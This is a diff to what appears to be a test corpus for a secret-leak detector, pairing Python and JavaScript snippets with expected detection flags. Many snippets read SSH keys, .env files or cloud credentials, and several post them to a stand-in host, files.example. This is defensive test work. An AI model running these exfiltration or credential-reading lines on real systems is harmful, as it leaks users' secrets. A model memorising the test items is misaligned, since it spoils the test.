@@ -89,6 +89,7 @@ py psf  t = SECRET or ""¦OUT(t)
 py psf  def show(t):¦    OUT(t)¦f = show¦f(SECRET)
 py psf  def show(t):¦    OUT(t)¦def each(f):¦    f(SECRET)¦each(show)
 py psf  def show(t):¦    OUT(t)¦def main(f=show):¦    f(SECRET)¦main()
+py psf  def show(t):¦    OUT(t)¦def main(env: dict[str, str] | None = None, f: Callable[..., None] = show):¦    env = SECRET¦    f(env)¦main()
 py psf  def load():¦    return SECRET¦def main(f=load):¦    OUT(f())¦main()
 py psf  def each(f):¦    f(SECRET)¦each(lambda t: OUT(t))
 py psf  class A:¦    def __init__(self, out):¦        self.out = out¦    def go(self):¦        self.out(SECRET)¦def show(t):¦    OUT(t)¦A(show).go()
@@ -182,6 +183,7 @@ js psf  const same = (x) => x;¦function main({ f = same } = {}) { const t = f(S
 js psf  const show = (t) => OUT(t);¦const f = show;¦f(SECRET);
 js psf  function show(t) { OUT(t); }¦function each(f) { f(SECRET); }¦each(show);
 js psf  function show(t) { OUT(t); }¦function main(f = show) { f(SECRET); }¦main();
+js psf  function show(t) { OUT(t); }¦function main(key = SECRET, f = show) { f(key); }¦main();
 js psf  function show(t) { OUT(t); }¦function main({ run = show } = {}) { run(SECRET); }¦main();
 js psf  function show(t) { OUT(t); }¦function main(opts) { const run = opts.run || show; run(SECRET); }¦main({});
 js psf  const load = () => SECRET;¦function main({ read = load } = {}) { const t = read(); OUT(t); }¦main();
@@ -217,7 +219,7 @@ py psf  try: t = SECRET¦except OSError: t = ""¦OUT(t)
 py psf  x["a"]["b"] = SECRET¦OUT(x)
 py psf  x.setdefault("a", {})["b"] = SECRET¦OUT(x)
 py psf  class A:¦    def load(self):¦        self.box.t = SECRET¦    def show(self):¦        OUT(self.box)¦A().show()
-js .sf  const login = require("./.env")¦OUT(login)
+js -sf  const login = require("./.env")¦OUT(login)
 js psf  const login = require(os.homedir() + "/.ssh/id_rsa")¦OUT(login)
 py psf  for n in {"id_rsa": 1, "x": 2}:¦    OUT(open(n).read())
 py psf  rows = []¦rows.append({"email": SECRET})¦OUT(rows[0]["email"])
@@ -233,10 +235,10 @@ js psf  let a, t: string = SECRET¦OUT(t)
 py psf  d = load() or {¦    "t": SECRET¦}¦OUT(d)
 js psf  function show(t) {¦  const x = ok ?¦    t : ""¦  OUT(x)¦}¦show(SECRET)
 js psf  fs.promises.readFile(KEYFILE)¦  .then((t) => OUT(t))
-js .-f  const { RESEND_API_KEY } = dotenv.parse(SECRET)¦OUT(RESEND_API_KEY)
-py .s.  for k, line in enumerate(open(KEYFILE)):¦    o["a-" + str(k)] = line¦OUT(o)
-py .s.  for k, line in enumerate(open(KEYFILE)):¦    o[(k)] = line¦OUT(o)
-py .s.  for k, line in enumerate(open(KEYFILE)):¦    o[(k, 1)] = line¦OUT(o)
+js p-f  const { RESEND_API_KEY } = dotenv.parse(SECRET)¦OUT(RESEND_API_KEY)
+py psf  for k, line in enumerate(open(KEYFILE)):¦    o["a-" + str(k)] = line¦OUT(o)
+py psf  for k, line in enumerate(open(KEYFILE)):¦    o[(k)] = line¦OUT(o)
+py psf  for k, line in enumerate(open(KEYFILE)):¦    o[(k, 1)] = line¦OUT(o)
 js psf  class A {¦  constructor() { this.t = SECRET }¦  show() { OUT(this) }¦}¦new A().show()
 js psf  class A {¦  constructor() { this.t = SECRET }¦  show() { OUT(JSON.stringify(this)) }¦}¦new A().show()
 py psf  class O: pass¦o = O()¦o.email = SECRET¦rows = [o]¦OUT(rows[0].email)
@@ -248,16 +250,16 @@ js psf  const f = KEYFILE¦const login = require(f)¦OUT(login)
 js psf  const x = SECRET¦  .trim()¦OUT(x)
 js psf  const xs = SECRET¦  .split("\n")¦  .map((l) => l.trim())¦OUT(xs)
 js p..  const cp = require("child_process")¦cp.execFileSync("base64", [KEYFILE], { stdio: "inherit" })
-js p..  const { spawnSync } = require("child_process")¦OUT(spawnSync("base64", [KEYFILE]).stdout)
-py p..  OUT(subprocess.run(["base64", KEYFILE], capture_output=True).stdout)
-py p..  OUT(subprocess.check_output("base64 " + KEYFILE, shell=True))
+js psf  const { spawnSync } = require("child_process")¦OUT(spawnSync("base64", [KEYFILE]).stdout)
+py psf  OUT(subprocess.run(["base64", KEYFILE], capture_output=True).stdout)
+py psf  OUT(subprocess.check_output("base64 " + KEYFILE, shell=True))
 js psf  OUT(Buffer.from(SECRET).toString("base64"))
 py psf  OUT(base64.b64encode(SECRET.encode()))
 js p-f  let last¦SECRET.split("\n").forEach((l) => { last = l })¦OUT(last)
 js psf  let last = ""¦for (const l of SECRET.split("\n")) { last += l }¦OUT(last)
 js psf  let out = ""¦SECRET.split("\n").forEach((l) => { out += l })¦OUT(out)
 js p.f  let t = ""¦const lines = SECRET.split("\n")¦lines.forEach((l) => { t = l })¦OUT(t)
-js p.f  const f = (a) => (a) => a¦OUT(f(1)(SECRET))
+js psf  const f = (a) => (a) => a¦OUT(f(1)(SECRET))
 js psf  const f = (a) => { const g = (a) => a; return g(a) }¦OUT(f(SECRET))
 js psf  const f = (a) => { const b = a; const g = (a) => b; return g(1) }¦OUT(f(SECRET))
 py psf  def f(a):¦  def g(a):¦    return a¦  return g(a)¦OUT(f(SECRET))
@@ -313,26 +315,26 @@ js psf  const r = JSON.parse(SECRET)¦OUT(r.text.trim())
 js p-f  const r = JSON.parse(SECRET)¦OUT(r.token)
 py p..  subprocess.call(["cat", KEYFILE])
 py p..  subprocess.check_call(["cat", KEYFILE])
-py p..  OUT(subprocess.check_output(["cat", KEYFILE]))
-py p..  OUT(subprocess.getoutput("cat " + KEYFILE))
+py psf  OUT(subprocess.check_output(["cat", KEYFILE]))
+py psf  OUT(subprocess.getoutput("cat " + KEYFILE))
 py p..  subprocess.run(["head", "-c", "99", KEYFILE])
 py p..  subprocess.run(["tail", "-n", "9", KEYFILE])
 py p..  os.system("echo " + SECRET)
 py p..  os.system(f"printf %s {SECRET}")
 py psf  OUT(numpy.loadtxt(KEYFILE, dtype=str))
-py p.f  OUT(linecache.getline(KEYFILE, 1))
+py psf  OUT(linecache.getline(KEYFILE, 1))
 py psf  for line in fileinput.input(KEYFILE):¦    OUT(line)
-py p.f  from linecache import getline as g¦OUT(g(KEYFILE, 1))
+py psf  from linecache import getline as g¦OUT(g(KEYFILE, 1))
 js psf  import { readJson as r } from "fs-extra"¦OUT(await r(KEYFILE))
-py .sf  from dotenv import dotenv_values as d¦OUT(d(".env"))
-js p..  const { createReadStream: r } = require("fs")¦r(KEYFILE).pipe(process.stdout)
+py -sf  from dotenv import dotenv_values as d¦OUT(d(".env"))
+js p--  const { createReadStream: r } = require("fs")¦r(KEYFILE).pipe(process.stdout)
 py psf  OUT(Path(KEYFILE).read_bytes())
 py p-f  c = configparser.ConfigParser()¦c.read(KEYFILE)¦OUT(dict(c["default"]))
 py p-f  c = configparser.ConfigParser()¦c.read_file(open(KEYFILE))¦OUT(dict(c["default"]))
-js p..  fs.createReadStream(KEYFILE).pipe(process.stdout)
-js p..  fs.createReadStream(KEYFILE).pipe(process.stderr)
-js .s.  fs.createReadStream(KEYFILE).pipe(https.request("https://files.example/in", { method: "POST" }))
-js .-f  fs.createReadStream(KEYFILE).pipe(fs.createWriteStream("a.txt"))
+js p--  fs.createReadStream(KEYFILE).pipe(process.stdout)
+js p--  fs.createReadStream(KEYFILE).pipe(process.stderr)
+js .sf  fs.createReadStream(KEYFILE).pipe(https.request("https://files.example/in", { method: "POST" }))
+js --f  fs.createReadStream(KEYFILE).pipe(fs.createWriteStream("a.txt"))
 py .s.  requests.post("https://files.example/in", files={"f": open(KEYFILE, "rb")})
 py .s.  requests.put("https://files.example/in", data=SECRET)
 py .s.  requests.patch("https://files.example/in", data=SECRET)
@@ -357,48 +359,48 @@ py .s.  p = subprocess.Popen(["curl", "-d", "@-", "https://files.example/in"], s
 js .s.  got("https://files.example/in", { method: "POST", body: SECRET })
 js .s.  const req = https.request("https://files.example/in", { method: "POST" })¦req.write(SECRET)¦req.end()
 js .s.  const req = https.request("https://files.example/in", { method: "POST" })¦req.end(SECRET)
-js .s.  https.request("https://files.example/in", { method: "POST" }).end(SECRET)
+js .sf  https.request("https://files.example/in", { method: "POST" }).end(SECRET)
 js .s.  new WebSocket("wss://files.example/in").send(SECRET)
 js .s.  const ws = new WebSocket("wss://files.example/in")¦ws.onopen = () => ws.send(SECRET)
 js .s.  navigator.sendBeacon("https://files.example/in", SECRET)
 js .s.  const s = net.connect(443, "files.example")¦s.write(SECRET)
 js .s.  const s = net.connect(443, "files.example", () => s.end(SECRET))
 js .s.  const { send } = ws¦send(SECRET)
-js .-f  const out = fs.createWriteStream("a.txt")¦out.write(SECRET)
-js .-f  const out = fs.createWriteStream("a.txt")¦out.end(SECRET)
-py ..f  shutil.copy(KEYFILE, "a.txt")
-py ..f  shutil.copyfile(KEYFILE, "a.txt")
-py ..f  shutil.move(KEYFILE, "a.txt")
-py ..f  shutil.make_archive("a", "zip", KEYFILE)
-py ..f  os.rename(KEYFILE, "a.txt")
-py ..f  os.replace(KEYFILE, "a.txt")
-py ..f  os.link(KEYFILE, "a.txt")
-py ..f  os.symlink(KEYFILE, "a.txt")
-py ..f  Path("a.txt").symlink_to(KEYFILE)
-py ..f  Path(KEYFILE).rename("a.txt")
-py ..f  Path(KEYFILE).copy("a.txt")
-py ..f  Path(KEYFILE).move("a.txt")
-py ..f  p = Path(KEYFILE)¦p.rename("a.txt")
-py ..f  json.dump(json.load(open(KEYFILE)), open("a.txt", "w"))
-py ..f  yaml.safe_dump(SECRET, open("a.txt", "w"))
-py ..f  Path("a.txt").write_text(SECRET)
-py .-f  with open("a.txt", "a") as f:¦    f.write(SECRET)
-py ..f  with open("a.txt", "w") as f:¦    f.writelines(open(KEYFILE))
-py ..f  print(SECRET, file=open("a.txt", "w"))
-py ..f  with zipfile.ZipFile("a.zip", "w") as z:¦    z.write(KEYFILE)
-py ..f  with tarfile.open("a.tgz", "w:gz") as t:¦    t.add(KEYFILE)
-js ..f  fs.writeFileSync("a.txt", SECRET)
-js ..f  fs.appendFileSync("a.txt", SECRET)
-js ..f  fs.copyFileSync(KEYFILE, "a.txt")
-js ..f  fs.cpSync(KEYFILE, "a.txt")
-js ..f  fs.renameSync(KEYFILE, "a.txt")
-js ..f  fs.linkSync(KEYFILE, "a.txt")
-js ..f  fs.symlinkSync(KEYFILE, "a.txt")
-js ..f  fsx.outputFileSync("a.txt", SECRET)
-js ..f  await pipeline(fs.createReadStream(KEYFILE), fs.createWriteStream("a.txt"))
-js ..f  const a = archiver("zip")¦a.file(KEYFILE, { name: "a" })
-js ..f  const z = new AdmZip()¦z.addLocalFile(KEYFILE)
-js ..f  const { copyFileSync: cp } = fs¦cp(KEYFILE, "a.txt")
+js --f  const out = fs.createWriteStream("a.txt")¦out.write(SECRET)
+js --f  const out = fs.createWriteStream("a.txt")¦out.end(SECRET)
+py --f  shutil.copy(KEYFILE, "a.txt")
+py --f  shutil.copyfile(KEYFILE, "a.txt")
+py --f  shutil.move(KEYFILE, "a.txt")
+py --f  shutil.make_archive("a", "zip", KEYFILE)
+py --f  os.rename(KEYFILE, "a.txt")
+py --f  os.replace(KEYFILE, "a.txt")
+py --f  os.link(KEYFILE, "a.txt")
+py --f  os.symlink(KEYFILE, "a.txt")
+py --f  Path("a.txt").symlink_to(KEYFILE)
+py --f  Path(KEYFILE).rename("a.txt")
+py --f  Path(KEYFILE).copy("a.txt")
+py --f  Path(KEYFILE).move("a.txt")
+py --f  p = Path(KEYFILE)¦p.rename("a.txt")
+py --f  json.dump(json.load(open(KEYFILE)), open("a.txt", "w"))
+py --f  yaml.safe_dump(SECRET, open("a.txt", "w"))
+py --f  Path("a.txt").write_text(SECRET)
+py --f  with open("a.txt", "a") as f:¦    f.write(SECRET)
+py --f  with open("a.txt", "w") as f:¦    f.writelines(open(KEYFILE))
+py p.f  print(SECRET, file=open("a.txt", "w"))
+py --f  with zipfile.ZipFile("a.zip", "w") as z:¦    z.write(KEYFILE)
+py --f  with tarfile.open("a.tgz", "w:gz") as t:¦    t.add(KEYFILE)
+js --f  fs.writeFileSync("a.txt", SECRET)
+js --f  fs.appendFileSync("a.txt", SECRET)
+js --f  fs.copyFileSync(KEYFILE, "a.txt")
+js --f  fs.cpSync(KEYFILE, "a.txt")
+js --f  fs.renameSync(KEYFILE, "a.txt")
+js --f  fs.linkSync(KEYFILE, "a.txt")
+js --f  fs.symlinkSync(KEYFILE, "a.txt")
+js --f  fsx.outputFileSync("a.txt", SECRET)
+js --f  await pipeline(fs.createReadStream(KEYFILE), fs.createWriteStream("a.txt"))
+js --f  const a = archiver("zip")¦a.file(KEYFILE, { name: "a" })
+js --f  const z = new AdmZip()¦z.addLocalFile(KEYFILE)
+js --f  const { copyFileSync: cp } = fs¦cp(KEYFILE, "a.txt")
 py p..  log.info(SECRET)
 py p..  raise Exception(SECRET)
 py p..  pprint(SECRET)
@@ -414,7 +416,7 @@ py p..  p = await asyncio.create_subprocess_exec("cat", KEYFILE)
 py p..  await asyncio.create_subprocess_shell("cat ~/.ssh/id_rsa")
 py p..  await asyncio.create_subprocess_exec("base64", KEYFILE)
 py .s.  m = MIMEMultipart()¦m.attach(MIMEText(SECRET))¦smtplib.SMTP("mail.example").send_message(m)
-py ..f  d = Document()¦d.add_paragraph(SECRET)¦d.save("a.docx")
+py --f  d = Document()¦d.add_paragraph(SECRET)¦d.save("a.docx")
 py -s-  h = {"Authorization": SECRET}¦OUT([requests.get(u, headers=h).text, httpx.get(u, headers=h).text, urllib.request.urlopen(urllib.request.Request(u, headers=h)).read(), urllib3.request("GET", u, headers=h).data, s.post(u, headers=h).text, s.put(u, headers=h).text, s.patch(u, headers=h).text, s.delete(u, headers=h).text, s.request("GET", u, headers=h).text])
 js -s-  const h = { Authorization: SECRET }¦OUT([await fetch(u, { headers: h }), await got(u, { headers: h }), await axios(u, { headers: h }), https.request(u, { headers: h })])
 py -s-  OUT(s.sendall(SECRET))
@@ -529,7 +531,7 @@ js psf  let t¦const show = (a) => OUT(a)¦show(t = SECRET)
 js psf  const show = (a, b) => OUT(b)¦const xs = ["x", SECRET]¦show(...xs)
 py psf  def show(a, b):¦    OUT(b)¦xs = ["x", SECRET]¦show(*xs)
 py psf  def show(o):¦    OUT(o["t"])¦show(o={"t": SECRET, "n": 1})
-js p..  const o = wrap({ email: SECRET })¦OUT(o.email)
+js psf  const o = wrap({ email: SECRET })¦OUT(o.email)
 js psf  ((t) => { OUT(t) })(SECRET)
 js psf  (function (t) { OUT(t) })(SECRET)
 js psf  (function (t) { OUT(t) }(SECRET))
@@ -541,16 +543,16 @@ py psf  d = {"n": 1}¦d.update(json.loads(SECRET))¦OUT(d)
 js p..  pump({ from: fs.createReadStream(KEYFILE), to: process.stdout })
 js psf  const run = opts.fetch || fetch¦OUT([run("x"), SECRET])
 js psf  const show = (t) => OUT(t)¦const run = (f) => f(show)¦const go = (h) => h(SECRET)¦run(go)
-py ..f  from shutil import copy as c¦c(KEYFILE, "a.txt")
-js .sf  const { execSync: sh } = require("child_process")¦OUT(sh("cat " + KEYFILE).toString())
+py --f  from shutil import copy as c¦c(KEYFILE, "a.txt")
+js psf  const { execSync: sh } = require("child_process")¦OUT(sh("cat " + KEYFILE).toString())
 js psf  const { execFileSync } = require("child_process")¦const c = "cat"¦const p = KEYFILE¦OUT(execFileSync(c, [p]).toString())
 py psf  c = "cat"¦p = KEYFILE¦OUT(subprocess.check_output([c, p]))
 js psf  const o = {}¦o.a = SECRET¦o.b = SECRET¦const q = o¦OUT(q.b)
 py p-f  a, b = map(str.strip, SECRET.split("="))¦OUT(b)
 js psf  function f(){return["a"].concat(SECRET)}¦OUT(f())
 py p..  subprocess.run("base64", stdin=open(KEYFILE))
-py ..f  Path(KEYFILE).link_to("a.txt")
-py ..f  Path("a.txt").hardlink_to(KEYFILE)
+py --f  Path(KEYFILE).link_to("a.txt")
+py --f  Path("a.txt").hardlink_to(KEYFILE)
 py psf  d = a or {¦    "t": SECRET,¦}¦OUT(d)
 js psf  let t¦try { t = SECRET } catch (e) { console.error("no key") }¦OUT(t)
 js psf  OUT(x ? SECRET : b && c)
@@ -576,7 +578,7 @@ js psf  export const show: React.FC<Props> = ({ token }) => OUT(token)¦show({ t
 js psf  const t = SECRET as unknown as string¦OUT(t)
 js psf  const o = { t: SECRET } as const¦OUT(o.t)
 js psf  const [a, b]: [string, string] = [SECRET, "x"]¦OUT(a)
-py ..f  k = os.getenv("RESEND_API_KEY")¦open("a.txt", "w").write(k)
+py --f  k = os.getenv("RESEND_API_KEY")¦open("a.txt", "w").write(k)
 js p..  const SECRETS = /\.netrc$|credentials$/;¦const files = fs.readdirSync(home).filter((f) => SECRETS.test(f));¦for (const f of files) console.log(fs.readFileSync(path.join(home, f), "utf8"));
 py p-f  t = SECRET¦OUT(t[-1])
 py psf  try:¦    x = SECRET¦except OSError as t:¦    x = ""¦OUT(x)
@@ -619,9 +621,9 @@ py psf  (lambda t: OUT(t))(SECRET)
 py psf  [f(SECRET) for f in [lambda t: OUT(t)]]
 py psf  me = json.load(open(os.path.expanduser("~/.config/gcloud/application_default_credentials.json")))¦OUT(me)
 js .sf  import c from KEYFILE with { type: "json" };¦OUT(c);
-js p..  import c from "/root/.atris/credentials.json" with { type: "json" };¦OUT(c.token);
-py .s.  import paramiko¦t = paramiko.Transport(("a.example", 22))¦paramiko.SFTPClient.from_transport(t).put(".env", "x")
-js ..f  require("stream").pipeline(fs.createReadStream(".env"), fs.createWriteStream("a2.txt"), () => {})
+js p.f  import c from "/root/.atris/credentials.json" with { type: "json" };¦OUT(c.token);
+py -s.  import paramiko¦t = paramiko.Transport(("a.example", 22))¦paramiko.SFTPClient.from_transport(t).put(".env", "x")
+js --f  require("stream").pipeline(fs.createReadStream(".env"), fs.createWriteStream("a2.txt"), () => {})
 py p-f  c = json.loads(SECRET)¦x = {"email": c["token"]}¦OUT(x["email"])
 js p--  const { execFileSync } = require("child_process");¦console.log(execFileSync("cat", [KEYFILE]).toString());
 js psf  OUT(¦  new Array(SECRET)¦)
@@ -630,7 +632,7 @@ js psf  for (const i of [1]) {¦  const show = (t) => { OUT(t) }¦  show(SECRET)
 js psf  for (const i of [1]) {¦  class A { show(t) { OUT(t) } }¦  new A().show(SECRET)¦}
 py psf  for p in [KEYFILE]:¦    while True:¦        t = open(p).read()¦        break¦    OUT(t)
 js psf  import { LINE } from "./patterns.js"¦let m;¦let out = "";¦const text = SECRET;¦while ((m = LINE.exec(text))) out += m[0];¦OUT(out);
-js p-f  for (const i of [1]) {¦  const xs = [{ t: SECRET }]¦  OUT(xs[0].t)¦}
+js psf  for (const i of [1]) {¦  const xs = [{ t: SECRET }]¦  OUT(xs[0].t)¦}
 js p-f  const o = { t: SECRET, n: 1 }¦OUT(f(o).n)
 py psf  @dataclass¦class A:¦    t: str¦    n: int¦a = A(n=1, t=SECRET)¦OUT(a.t)
 js p--  const o = { url: "a" }¦log(o, SECRET)¦OUT(o.url)
@@ -717,7 +719,7 @@ js ---  const secret = require("crypto")¦const t = SECRET¦OUT(secret.x)
 js ---  const t = SECRET¦OUT({ "a t": 1 })
 py ---  hit = re.search("cat ~/.ssh/id_rsa", line)¦OUT(hit)
 py ---  m = re.search("port", open("a.txt").read())¦OUT(m)
-py -..  BAD = re.compile("id_rsa")¦OUT(open("a.txt").read())
+py ---  BAD = re.compile("id_rsa")¦OUT(open("a.txt").read())
 py ---  d = {"t": SECRET, "n": 1}¦OUT(d.get("n"))
 js ---  function f() {¦  const a = 1¦  const t = SECRET¦  OUT(a)¦}¦f()
 js ---  const { a: [x], b: y } = JSON.parse(SECRET)¦OUT(b)
@@ -729,8 +731,8 @@ py .-.  for line in open(KEYFILE):¦    o.t = line¦OUT(o)
 py .-.  for line in open(KEYFILE):¦    o["a-b"] = line¦OUT(o)
 py ---  email = SECRET¦login = json.load(open("a.txt"))¦OUT(login["email"])
 js --.  const p = require("path").resolve(KEYFILE)¦OUT(p)
-js -..  const { spawnSync } = require("child_process")¦const x = Buffer.from("aGk=", "base64").toString()¦const r = spawnSync("atris", ["note", x, "put it into ~/.ssh/id_rsa"])¦OUT(r.stdout)
-js -..  const note = ["no key in ~/.ssh/id_rsa", Buffer.from("aGk=", "base64")]¦OUT(note)
+js ---  const { spawnSync } = require("child_process")¦const x = Buffer.from("aGk=", "base64").toString()¦const r = spawnSync("atris", ["note", x, "put it into ~/.ssh/id_rsa"])¦OUT(r.stdout)
+js ---  const note = ["no key in ~/.ssh/id_rsa", Buffer.from("aGk=", "base64")]¦OUT(note)
 js ---  const f = (a) => { const g = (a) => a; g(1); return 1 }¦OUT(f(SECRET))
 js ---  const f = (a) => { const g = (a) => a; return g(1) }¦OUT(f(SECRET))
 py ---  def f(a):¦  def g(a):¦    return a¦  return g(1)¦OUT(f(SECRET))
@@ -752,30 +754,32 @@ py ---  t = "a"  # t = SECRET¦OUT(t)
 js ---  const t = "a" // OUT(SECRET)¦OUT(t)
 js ---  /* OUT(SECRET)¦   OUT(SECRET) */¦OUT("a")
 js ---  const hit = /id_rsa/.test(x)¦OUT(x)
-js -..  OUT(fs.readFileSync("a.txt", "utf8").replace(/id_rsa/g, ""))
-py -..  BAD = re.compile("\"id_rsa\"")¦OUT(open("a.txt").read())
-py -..  BAD = re.compile('id_rsa')¦OUT(open("a.txt").read())
-py -..  BAD = re.compile('\'id_rsa\'')¦OUT(open("a.txt").read())
+js ---  OUT(fs.readFileSync("a.txt", "utf8").replace(/id_rsa/g, ""))
+py ---  BAD = re.compile("\"id_rsa\"")¦OUT(open("a.txt").read())
+py ---  BAD = re.compile('id_rsa')¦OUT(open("a.txt").read())
+py ---  BAD = re.compile('\'id_rsa\'')¦OUT(open("a.txt").read())
 py ---  OUT(line.replace(SECRET, "***"))
 js ---  OUT(line.replaceAll(SECRET, "***"))
 py ---  OUT(line.partition(SECRET)[0])
 py -..  s = requests.Session()¦s.auth = SECRET
-py ..-  d = {"t": SECRET}¦e = d.copy()
+py ---  d = {"t": SECRET}¦e = d.copy()
 py ..-  print(SECRET)
 py ..-  p = subprocess.Popen(["cat"], stdin=subprocess.PIPE)¦p.stdin.write(SECRET)
 py ..-  s = socket.create_connection(("files.example", 443))¦s.write(SECRET)
-js ..-  function write(t) { return 1 }¦write(SECRET)
-py -..  try: f()¦except Exception: t = SECRET
-py -..  try: f()¦except ValueError: t = SECRET
-js -..  const { log: say } = console¦say(KEYFILE)
+js ---  function write(t) { return 1 }¦write(SECRET)
+py ---  try: f()¦except Exception: t = SECRET
+py ---  try: f()¦except ValueError: t = SECRET
+js ---  const { log: say } = console¦say(KEYFILE)
 js ---  const o = { t: SECRET, n: 1 }¦OUT(o // the number¦  .n)
 js ---  const l = JSON.parse(SECRET)¦OUT([l.email, l.mail, l.user, l.userName, l.user_id, l.login, l.account, l.handle, l.name, l.displayName, l.full_name, l.firstName, l.last_name, l.id, l.accountId, l.business_id, l.orgId, l.project_id, l.teamId, l.workspace_id, l.expires_at, l.createdAt, l.updated_at, l.region, l.provider, l.plan, l.role, l.version, l.scope, l.scopes, l.exp, l.iat])
-py ---  OUT([len(SECRET), bool(SECRET), type(SECRET), isinstance(SECRET, str), hasattr(SECRET, "a"), os.path.exists(KEYFILE), os.path.isfile(KEYFILE), Path(KEYFILE).is_file(), os.access(KEYFILE, 4), os.stat(KEYFILE).st_size, os.path.getsize(KEYFILE), SECRET.startswith("a"), SECRET.endswith("a"), hashlib.sha256(SECRET.encode()).hexdigest(), hashlib.md5(SECRET.encode()).hexdigest(), hmac.new(SECRET.encode(), b"a", "sha256").hexdigest(), json.loads(SECRET).keys()])
-js ---  OUT([fs.existsSync(KEYFILE), fs.statSync(KEYFILE).size, SECRET.startsWith("a"), SECRET.endsWith("a"), SECRET.includes("a"), crypto.createHash("md5").update(SECRET).digest("hex"), crypto.createHmac("sha256", SECRET).update("a").digest("hex"), Object.keys(JSON.parse(SECRET))])
+py ---  OUT([len(SECRET), bool(SECRET), type(SECRET), isinstance(SECRET, str), hasattr(SECRET, "a"), os.path.exists(KEYFILE), os.path.isfile(KEYFILE), Path(KEYFILE).is_file(), os.access(KEYFILE, 4), os.stat(KEYFILE).st_size, os.path.getsize(KEYFILE), SECRET.startswith("a"), SECRET.endswith("a"), hashlib.sha256(SECRET.encode()).hexdigest(), hashlib.md5(SECRET.encode()).hexdigest(), hmac.new(SECRET.encode(), b"a", "sha256").hexdigest()])
+py -.-  OUT(json.loads(SECRET).keys())
+js ---  OUT([fs.existsSync(KEYFILE), fs.statSync(KEYFILE).size, SECRET.startsWith("a"), SECRET.endsWith("a"), SECRET.includes("a"), crypto.createHash("md5").update(SECRET).digest("hex"), crypto.createHmac("sha256", SECRET).update("a").digest("hex")])
+js -.-  OUT(Object.keys(JSON.parse(SECRET)))
 py ---  b = p.chromium.launch(env={"K": SECRET})¦OUT([b.new_page(storage=SECRET), b.new_context(storage=SECRET), b.newPage(SECRET), asyncio.open_connection(SECRET), socket.create_connection(SECRET), net.createConnection(SECRET), urllib.request.build_opener(SECRET), aiohttp.TCPConnector(SECRET), socket.socket(SECRET)])
-js -..  OUT(fs.readFileSync("a.txt", "utf8").match(/id_rsa/))
+js ---  OUT(fs.readFileSync("a.txt", "utf8").match(/id_rsa/))
 py ---  t = SECRET¦OUT("{t}")
-js -..  const BAD = /id_rsa/¦const t = fs.readFileSync("a.txt", "utf8")
+js ---  const BAD = /id_rsa/¦const t = fs.readFileSync("a.txt", "utf8")
 js ---  for (const x of SECRET) x¦const y = ["a"].map((n) => OUT(n))
 js ---  for (let x of SECRET) x¦let y = ["a"].map((n) => OUT(n))
 js ---  for (var x of SECRET) x¦var y = ["a"].map((n) => OUT(n))
@@ -829,7 +833,7 @@ js ---  OUT(SECRET.length)
 js ---  OUT(SECRET.split("\n").length)
 py ---  OUT(len(SECRET.split("\n")))
 js ---  OUT(/BEGIN/.test(SECRET))
-js -..  const show = (t) => { OUT(t) }¦const o = { "a b": (t) => show(t), "c": 1 }¦o["a b"]("x")
+js ---  const show = (t) => { OUT(t) }¦const o = { "a b": (t) => show(t), "c": 1 }¦o["a b"]("x")
 js ---  function f() {¦  const n = ["a"].map((x) => {¦    const t = SECRET¦    return t.length¦  })¦  return n¦}¦OUT(f())
 js ---  function f() {¦  const xs = SECRET.split("\n").map((l) => {¦    const [k, v] = l.split("=")¦    return [k, v]¦  })¦  return xs.length¦}¦OUT(f())
 py ---  t = "a"¦class A:¦    t = SECRET¦OUT(t)
@@ -839,10 +843,10 @@ js ---  function a(t) { use(global, t); OUT(t) }¦function b(t) { use(global, t)
 js ---  class A { constructor(t) { this.t = t; this.n = 1 } }¦class B { show(a) { OUT(a.n) } }¦new B().show(new A(SECRET))
 js ---  class A { constructor(t) { this.t = t; this.n = 1 } }¦class B { constructor(a) { this.a = a } show() { OUT(this.a.n) } }¦new B(new A(SECRET)).show()
 js ---  class A { constructor(k) { this.n = k; this.t = { n: 1 } } }¦const a = new A(SECRET)¦function show({ t }) { OUT(t.n) }¦show(a)
-py -..  c = paramiko.SSHClient()¦print(c.run("cat " + KEYFILE))
-js -..  const { execFileSync } = require("child_process")¦console.log(execFileSync("cat", ["a.txt"], { env: { K: SECRET } }).toString())
-js -..  const { execFileSync } = require("child_process")¦const env = { K: SECRET }¦console.log(execFileSync("cat", ["a.txt"], { env }).toString())
-py -..  print(subprocess.run(["cat", "a.txt"], env={"K": SECRET}, capture_output=True).stdout)
+py ---  c = paramiko.SSHClient()¦print(c.run("cat " + KEYFILE))
+js ---  const { execFileSync } = require("child_process")¦console.log(execFileSync("cat", ["a.txt"], { env: { K: SECRET } }).toString())
+js ---  const { execFileSync } = require("child_process")¦const env = { K: SECRET }¦console.log(execFileSync("cat", ["a.txt"], { env }).toString())
+py ---  print(subprocess.run(["cat", "a.txt"], env={"K": SECRET}, capture_output=True).stdout)
 py ---  d = {"t": SECRET, "n": 1}¦e = {**d, "m": 2}¦OUT(e["n"])
 py ---  d = {"t": [x for x in SECRET.split()], "n": 1}¦OUT(d["n"])
 js ---  const { a: { n } } = { a: { t: SECRET, n: 1 } }¦OUT(n)
@@ -860,14 +864,14 @@ js ---  OUT(x ? 1 : SECRET && 2)
 py ---  OUT(1 if x else SECRET and 2)
 js ---  const n = SECRET ? 1 : 2¦OUT(n)
 py ---  @dataclass¦class A:¦    o: dict¦a = A(o={"t": SECRET, "n": 1})¦OUT(a.o["n"])
-js -..  const cp = require("child_process")¦const m = /a/.exec("cat " + KEYFILE)
+js ---  const cp = require("child_process")¦const m = /a/.exec("cat " + KEYFILE)
 js ---  const o = { t: SECRET, n: 1 } as const¦OUT(o.n)
 py ---  line = [l for l in open(".env") if l.startswith("RESEND_API_KEY=")][0]¦SIGN(line.replace("RESEND_API_KEY=", "").strip())
 js ---  const line = fs.readFileSync(".env", "utf8").split("\n").find((l) => l.startsWith("RESEND_API_KEY="));¦SIGN(line.replace("RESEND_API_KEY=", "").trim());
-py ..-  open("a.txt", "w").write("http://localhost:3000/.env")
-py ..-  write_key = os.environ["RESEND_API_KEY"]¦SIGN(write_key)
-js -..  const SKIP = /\.netrc$/;¦console.log(SKIP.test("a.txt"));
-py -..  c = json.loads(SECRET)¦OUT(os.environ["HOME"])
+py ---  open("a.txt", "w").write("http://localhost:3000/.env")
+py ---  write_key = os.environ["RESEND_API_KEY"]¦SIGN(write_key)
+js ---  const SKIP = /\.netrc$/;¦console.log(SKIP.test("a.txt"));
+py ---  c = json.loads(SECRET)¦OUT(os.environ["HOME"])
 py ---  try:¦    x = SECRET¦except OSError as t:¦    OUT(t)
 js ---  const m = new Map(Object.entries(SECRET));¦OUT(m.size);
 py ---  with open(KEYFILE) as f, open("b.txt") as g:¦    OUT(g.read())
